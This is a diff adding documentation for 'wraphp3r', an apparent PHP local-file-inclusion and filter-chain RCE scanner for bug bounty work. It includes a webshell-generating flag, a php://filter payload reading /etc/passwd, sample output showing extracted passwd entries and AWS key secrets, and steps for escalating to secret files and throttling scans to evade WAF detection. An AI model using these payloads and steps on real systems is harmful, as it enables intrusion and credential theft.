@@ -470,4 +470,102 @@ python3 wraphp3r.py "https://target.tld/" page --crawl
     <tr><td><code>--check</code></td><td>Validate environment (PHP, iconv, generator, generation).</td></tr>
     <tr><td><code>--chain "&lt;code&gt;"</code></td><td>Generate a chain for arbitrary PHP code.</td></tr>
     <tr><td><code>--webshell PARAM</code></td><td>Generate a chain with <code>system($_GET[PARAM])</code>.</td></tr>
-    <tr><td><code>--generator PATH
+    <tr><td><code>--generator PATH</code></td><td>Override the generator path for one call.</td></tr>
+    <tr><td><code>--no-auto-install</code></td><td>Do not auto-download on <code>--chain</code>.</td></tr>
+  </tbody>
+</table>
+
+<p>Cache location: <code>~/.local/share/wraphp3r/php_filter_chain_generator.py</code>. Environment override: <code>export SYNACKTIV_GENERATOR=/path/to/php_filter_chain_generator.py</code>.</p>
+
+<p>The main tool invokes the companion as <code>subprocess.run([sys.executable, "php_filter_chain_generator.py", "--chain", code])</code> and reads the chain from stdout. If the companion fails or is unavailable, filter-chain payloads are silently omitted — the scan still runs as pure LFI.</p>
+
+<hr>
+
+<h2 id="13-output-format">13. Output format</h2>
+
+<h3>Console</h3>
+
+<p>Progress spinner during scanning (suppressed if stderr is not a TTY):</p>
+
+<pre><code>[|] Tested: 1240 | Findings: 0 | Active Workers: 20
+</code></pre>
+
+<p>Verbose per-request line:</p>
+
+<pre><code>[*] php://filter/convert.base64-encode/resource=/etc/passwd | 200 | LFI | 0.95 | Content: root:x:0:0 | 42 passwd entries
+</code></pre>
+
+<p>Final summary:</p>
+
+<pre><code>=== SUMMARY ===
+Total tested: 8421
+Findings: 2
+Detected PHP: 8.2.15
+Detected glibc: 2.35
+CVE payloads used: 4
+[+] RCE CONFIRMED ON TARGET
+LFI (conf=0.98) [VERIFIED]: php://filter/convert.base64-encode/resource=/etc/passwd
+  Entries extracted: 42
+  Content: root:x:0:0 | daemon:x:1:1 | ...
+</code></pre>
+
+<h3>JSON</h3>
+
+<pre><code class="language-json">{
+  "scan_info": {
+    "total_tested": 8421,
+    "duration": 184.3,
+    "findings_count": 2,
+    "detected_php_version": "8.2.15",
+    "detected_glibc_version": "2.35",
+    "cve_payloads_used": 4,
+    "rce_confirmed": true,
+    "waf_detected": false
+  },
+  "findings": [
+    {
+      "type": "LFI",
+      "confidence": 0.98,
+      "payload": "php://filter/convert.base64-encode/resource=/etc/passwd",
+      "url": "https://target.tld/?page=...",
+      "details": {
+        "passwd_count": 42,
+        "passwd_lines": ["root:x:0:0:...", "..."],
+        "secrets": { "aws_access_key": ["AKIA..."] }
+      },
+      "content_snippet": "root:x:0:0 | daemon:x:1:1 | ...",
+      "verified": true
+    }
+  ]
+}
+</code></pre>
+
+<hr>
+
+<h2 id="14-workflow-recommendations">14. Workflow recommendations</h2>
+
+<h3>Recommended sequence in bug bounty</h3>
+
+<ol>
+  <li><strong>Recon</strong> — <code>--crawl --intensity light --output recon.json</code>.</li>
+  <li><strong>Focused scan</strong> — known parameter, <code>--target-file</code> for app-specific configs, <code>--rce-command "id"</code>.</li>
+  <li><strong>Escalation</strong> — if LFI confirmed but RCE failed, <code>--target-list secrets.txt</code> for <code>.env</code>, <code>.git/config</code>, keys.</li>
+  <li><strong>Stealth retry</strong> — if WAF detected, drop to <code>--threads 2 --delay 2 --intensity light</code>.</li>
+</ol>
+
+<h3>Default settings that matter</h3>
+
+<ul>
+  <li><code>--threads 20</code> is fine for staging, too high for production. Drop to <code>2–5</code> behind a WAF.</li>
+  <li><code>--delay 0.05</code> is fine for local, too aggressive for real targets. Use <code>1.0–2.0</code> for stealth.</li>
+  <li>Verification (default) adds ~10 requests per candidate. Worth it — the alternative is false positives in your report.</li>
+</ul>
+
+<h3>False-positive triage</h3>
+
+<ol>
+  <li>Re-run with <code>-v</code> and note the exact payload.</li>
+  <li>Send that payload manually (<code>curl</code>, Burp Repeater).</li>
+  <li>Check if the response is a reflection (<code>is_echo</code>), an error page, or an actual file.</li>
+  <li>If it's a reflection that slipped through: report the payload as a bug in <code>wraphp3r</code> issues, not to the target's bug bounty.</li>
+</ol>
